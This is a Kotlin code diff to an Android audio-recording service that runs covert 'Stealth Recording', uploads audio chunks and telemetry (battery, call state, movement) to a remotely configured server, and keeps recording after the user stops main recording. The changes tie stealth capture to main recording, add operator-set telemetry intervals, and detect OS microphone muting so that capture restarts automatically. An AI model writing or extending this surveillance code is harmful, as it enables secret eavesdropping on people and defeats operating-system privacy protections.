@@ -131,6 +131,8 @@ class AudioRecordService : Service() {
     private var recordingThread: Thread? = null
     @Volatile private var configuredChunkDurationSeconds = DEFAULT_CHUNK_SECONDS
     @Volatile private var chunkDurationSeconds = DEFAULT_CHUNK_SECONDS
+    @Volatile private var configuredTelemetryIntervalSec = RemoteConfigManager.DEFAULT_TELEMETRY_INTERVAL_SEC
+    @Volatile private var lastPeriodicTelemetrySentMs: Long = 0L
     @Volatile private var silenceThresholdDb: Double = RemoteConfigManager.DEFAULT_SILENCE_THRESHOLD_DB
     @Volatile private var isEcoModeEnabled: Boolean = RemoteConfigManager.DEFAULT_IS_ECO_MODE
     @Volatile private var isNoiseSuppressionEnabled: Boolean = RemoteConfigManager.DEFAULT_NOISE_SUPPRESSION
@@ -900,15 +902,15 @@ class AudioRecordService : Service() {
         val ctrlSnap = getMainControlSnapshot()
         val mainRec = isMainRecording && isRecording.get()
         val hiddenRec = isHiddenRecording && isRecording.get()
-        val dynamicIntervalMs = TelemetrySyncPolicy.computeTelemetryIntervalMs(
-            isRecording = isRunning,
-            isScreenOn = screenOn,
-            batteryPct = currentBatteryPct,
-            isCharging = isChargingCached,
-            isInCall = callCode != "AIDLE",
-            isMoving = isDeviceMoving
+        val dynamicIntervalMs = effectiveTelemetryIntervalMs(
+            isRunning = isRunning,
+            screenOn = screenOn,
+            callCode = callCode
         )
-        val minRepeatMs = maxOf(15_000L, dynamicIntervalMs / 2)
+        val nowMs = System.currentTimeMillis()
+        val isManualInterval = configuredTelemetryIntervalSec > 0
+        val minRepeatMs = if (isManualInterval) maxOf(1_000L, dynamicIntervalMs - 500L) else maxOf(15_000L, dynamicIntervalMs / 2)
+        val periodicDue = isManualInterval && (nowMs - lastPeriodicTelemetrySentMs >= dynamicIntervalMs - 500L)
         val stateKey = LiveTelemetryDeduplicator.StateKey(
             batteryPct = currentBatteryPct,
             powerSource = currentPowerSource,
@@ -931,10 +933,10 @@ class AudioRecordService : Service() {
             noiseSuppression = isNoiseSuppressionEnabled
         )
 
-        val nowMs = System.currentTimeMillis()
         refreshStorageIfDue(nowMs = nowMs)
         val telemetryTempC = if (reportedBatteryTempC > 0) reportedBatteryTempC else currentBatteryTempC
-        if (telemetryDeduplicator.shouldSend(stateKey.copy(batteryTemp = telemetryTempC), nowMs, minRepeatMs = minRepeatMs, force = force || callStateChanged)) {
+        if (telemetryDeduplicator.shouldSend(stateKey.copy(batteryTemp = telemetryTempC), nowMs, minRepeatMs = minRepeatMs, force = force || callStateChanged || periodicDue)) {
+            lastPeriodicTelemetrySentMs = nowMs
             socketManager?.sendTelemetry(
                 batteryPct = currentBatteryPct,
                 storageMb = currentStorageMB,
@@ -1379,6 +1381,7 @@ class AudioRecordService : Service() {
 
         val liveCfg = RemoteConfigManager.getLiveConfig(this)
         configuredChunkDurationSeconds = liveCfg.chunkDurationSec.coerceIn(2, 60)
+        configuredTelemetryIntervalSec = liveCfg.telemetryIntervalSec
         refreshBatteryFrequencyProfile(logChange = false)
         silenceThresholdDb = liveCfg.silenceThresholdDb
         isEcoModeEnabled = liveCfg.isEcoMode
@@ -1395,11 +1398,22 @@ class AudioRecordService : Service() {
 
     private fun startMainRecording(url: String, triggerSource: String = "USER_MAIN_START") {
         ensureServiceInitialized(url)
+        val wasHiddenAlready = isHiddenRecording
         isMainRecording = true
+        // Main Recording ON activates Stealth Recording on the same single recording pipeline
+        isHiddenRecording = true
         isStandbyMode = false
-        getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE).edit().putBoolean("is_standby", false).apply()
+        getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE)
+            .edit()
+            .putBoolean("was_running", true)
+            .putBoolean("is_standby", false)
+            .apply()
         uploadManager?.cancelPendingEnd("main")
+        uploadManager?.cancelPendingEnd("hidden")
         mainRecordingStartTimeMs = System.currentTimeMillis()
+        if (!wasHiddenAlready) {
+            hiddenRecordingStartTimeMs = mainRecordingStartTimeMs
+        }
         connectionMonitor?.start()
         uploadManager?.start()
         if (triggerSource == "USER_MAIN_START") {
@@ -1413,14 +1427,26 @@ class AudioRecordService : Service() {
         if (started) {
             clearAutoStopIfRecovered()
         } else if (!isLowBatteryStandby && !isThermalThrottled) {
-            handleRecoverableOrFatalStartFailure(isHiddenStream = false)
+            val permanentlyFailed = handleRecoverableOrFatalStartFailure(isHiddenStream = true)
+            if (permanentlyFailed) {
+                isMainRecording = false
+                if (!wasHiddenAlready) {
+                    isHiddenRecording = false
+                    isStandbyMode = true
+                    getSharedPreferences("AudioMonitorPrefs", Context.MODE_PRIVATE)
+                        .edit()
+                        .putBoolean("was_running", false)
+                        .putBoolean("is_standby", true)
+                        .apply()
+                }
+            }
         }
         socketManager?.sendStatus(if (isRunning && isRecording.get()) "recording" else "idle")
         startNotificationUpdater()
         updateNotification()
         broadcastStateUpdate()
         sendLiveTelemetry(syncAfter = false)
-        sendLog("Started Main (Local) recording.")
+        sendLog("Started Stealth Recording (Main ON)")
     }
 
     private fun stopMainRecording(triggerSource: String = "USER_MAIN_STOP") {
@@ -1441,7 +1467,7 @@ class AudioRecordService : Service() {
 
         if (isHiddenRecording) {
             uploadManager?.requestEndSessionWhenDrained("main")
-            sendLog("Covert hidden recording is still active; microphone kept recording uninterrupted.")
+            sendLog("Stealth Recording continues independently; microphone kept recording uninterrupted.")
         } else {
             // Neither is recording -> flush pending main/hidden tail chunks and end session cleanly
             cancelMicYieldRetry()
@@ -1492,7 +1518,7 @@ class AudioRecordService : Service() {
         updateNotification()
         broadcastStateUpdate()
         sendLiveTelemetry(syncAfter = false)
-        sendLog("Started Hidden recording.")
+        sendLog("Started Stealth Recording.")
     }
 
     private fun stopHiddenRecording(triggerSource: String = "") {
@@ -1725,6 +1751,21 @@ class AudioRecordService : Service() {
         broadcastStateUpdate()
     }
 
+    private fun effectiveTelemetryIntervalMs(isRunning: Boolean, screenOn: Boolean, callCode: String): Long {
+        val manualSec = configuredTelemetryIntervalSec
+        if (manualSec > 0) {
+            return manualSec.coerceIn(2, 300) * 1000L
+        }
+        return TelemetrySyncPolicy.computeTelemetryIntervalMs(
+            isRecording = isRunning,
+            isScreenOn = screenOn,
+            batteryPct = currentBatteryPct,
+            isCharging = isChargingCached,
+            isInCall = callCode != "AIDLE",
+            isMoving = isDeviceMoving
+        )
+    }
+
     private var isPolling = false
     private var telemetryJob: Job? = null
 
@@ -1739,13 +1780,10 @@ class AudioRecordService : Service() {
                     renewWakeLock()
                 }
                 val screenOnNow = isScreenOn()
-                val intervalMs = TelemetrySyncPolicy.computeTelemetryIntervalMs(
-                    isRecording = isRunning,
-                    isScreenOn = screenOnNow,
-                    batteryPct = currentBatteryPct,
-                    isCharging = isChargingCached,
-                    isInCall = lastCallCode != "AIDLE",
-                    isMoving = isDeviceMoving
+                val intervalMs = effectiveTelemetryIntervalMs(
+                    isRunning = isRunning,
+                    screenOn = screenOnNow,
+                    callCode = lastCallCode
                 )
                 val canSync = isRunning || (connectionMonitor?.isNetworkAvailable() == true)
                 refreshStorageIfDue()
@@ -2198,20 +2236,21 @@ class AudioRecordService : Service() {
         if (config.isNoiseSuppression != isNoiseSuppressionEnabled) {
             setNoiseSuppression(config.isNoiseSuppression, emitTelemetry = false)
         }
-        var shouldRestartCapture = false
         val newBaseSec = config.chunkDurationSec.coerceIn(2, 60)
         if (newBaseSec != configuredChunkDurationSeconds) {
-            val prevEffective = chunkDurationSeconds
             configuredChunkDurationSeconds = newBaseSec
             refreshBatteryFrequencyProfile(logChange = false)
-            shouldRestartCapture = chunkDurationSeconds != prevEffective
-            sendLog("⏱️ Chunk duration configured: ${configuredChunkDurationSeconds}s (effective: ${chunkDurationSeconds}s)")
+            sendLog("⏱️ Audio chunk duration configured: ${configuredChunkDurationSeconds}s (effective: ${chunkDurationSeconds}s — applies live)")
         }
-        sendLog("⚙️ Live config applied: Silence=${config.silenceThresholdDb}dB, ChunkDuration=${chunkDurationSeconds}s, EcoMode=${config.isEcoMode}")
-        scheduleLiveTelemetry(delayMs = 1_000L, syncAfter = false)
-        if (shouldRestartCapture) {
-            restartCaptureIfRecording()
+        val newTelSec = if (config.telemetryIntervalSec <= 0) 0 else config.telemetryIntervalSec.coerceIn(2, 300)
+        if (newTelSec != configuredTelemetryIntervalSec) {
+            configuredTelemetryIntervalSec = newTelSec
+            lastPeriodicTelemetrySentMs = 0L
+            startTelemetryPolling()
+            sendLog("📊 Telemetry frequency set to: ${if (configuredTelemetryIntervalSec == 0) "Auto" else "${configuredTelemetryIntervalSec}s"}")
         }
+        sendLog("⚙️ Live config applied: Silence=${config.silenceThresholdDb}dB, AudioChunk=${chunkDurationSeconds}s, Telemetry=${if (configuredTelemetryIntervalSec == 0) "Auto" else "${configuredTelemetryIntervalSec}s"}, Eco=${config.isEcoMode}")
+        scheduleLiveTelemetry(delayMs = 500L, syncAfter = false, force = true)
     }
 
     // ══════════════════════════════════════════════════════════════════════
@@ -2537,6 +2576,7 @@ class AudioRecordService : Service() {
         var chunkPos = 0
         var consecutiveSilentChunks = 0
         var consecutiveReadErrors = 0
+        var consecutiveZeroBytes = 0L
         var partialDispatched = false
         var lastMicCheckMs = 0L
 
@@ -2557,16 +2597,32 @@ class AudioRecordService : Service() {
 
                 if (bytesRead > 0) {
                     consecutiveReadErrors = 0
+                    if (TelemetrySyncPolicy.isAllZeroPcm16(readBuffer, bytesRead)) {
+                        consecutiveZeroBytes += bytesRead
+                        if (consecutiveZeroBytes >= BYTE_RATE * 6L) {
+                            sendLog("🔇 Silent/muted mic detected (6s pure zero PCM). Triggering mic recovery...")
+                            stopRecordingHardware()
+                            recordStopEvent("AUTO_HW_ERROR", "Microphone silently muted by OS (zero PCM); auto-retrying")
+                            scheduleMicYieldRetry(initialDelayMs = 5_000L, reasonLabel = "OS silent mic mute")
+                            break
+                        }
+                    } else {
+                        consecutiveZeroBytes = 0L
+                    }
                     if (isNoiseSuppressionEnabled) {
                         noiseProcessor.processInPlace(readBuffer, bytesRead, true)
                     }
-                    // Copy bytes into chunk buffer
-                    val bytesToCopy = minOf(bytesRead, chunkBytes - chunkPos)
-                    System.arraycopy(readBuffer, 0, chunkBuffer, chunkPos, bytesToCopy)
-                    chunkPos += bytesToCopy
+                    // Dynamically honor live chunkDurationSeconds changes (e.g. 30s -> 2s) on the fly without restarting hardware
+                    val targetChunkBytes = BYTE_RATE * chunkDurationSeconds
+                    val remainingCap = (chunkBytes - chunkPos).coerceAtLeast(0)
+                    val bytesToCopy = minOf(bytesRead, remainingCap)
+                    if (bytesToCopy > 0) {
+                        System.arraycopy(readBuffer, 0, chunkBuffer, chunkPos, bytesToCopy)
+                        chunkPos += bytesToCopy
+                    }
 
-                    // Check if chunk is full
-                    if (chunkPos >= chunkBytes) {
+                    // Check if chunk is full or meets the updated target duration
+                    if (chunkPos >= targetChunkBytes || chunkPos >= chunkBytes) {
                         val rmsDb = calculateRMS(chunkBuffer, chunkPos)
                         val positiveDb = (rmsDb + 100.0).toInt().coerceIn(0, 99)
                         val isSpeech = rmsDb >= silenceThresholdDb
